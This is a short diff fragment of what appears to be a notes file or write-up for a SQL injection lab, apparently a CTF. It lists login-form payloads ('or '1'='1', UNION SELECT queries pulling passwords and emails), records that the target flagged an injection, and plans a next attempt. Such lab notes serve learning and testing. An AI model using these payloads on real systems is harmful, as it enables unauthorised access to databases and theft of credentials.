@@ -27,3 +27,15 @@ pass: 'admin' or '1'='1
 username: ' UNION SELECT 'pass' AS password FROM admins WHERE '1' = '1
 pass: pass
 
+username: ' UNION SELECT email FROM emails WHERE '1'='1
+pass: pass
+
+
+<img width="620" height="445" alt="image" src="https://github.com/user-attachments/assets/43a5bd0c-d1ef-4079-9a28-78df5a7d378b" />
+
+This gave me the error that SQL injection was detected
+
+Let's take off the ' and see what happens. 
+
+<img width="444" height="292" alt="image" src="https://github.com/user-attachments/assets/369c401b-413c-46db-b795-c57254bf4e24" />
+
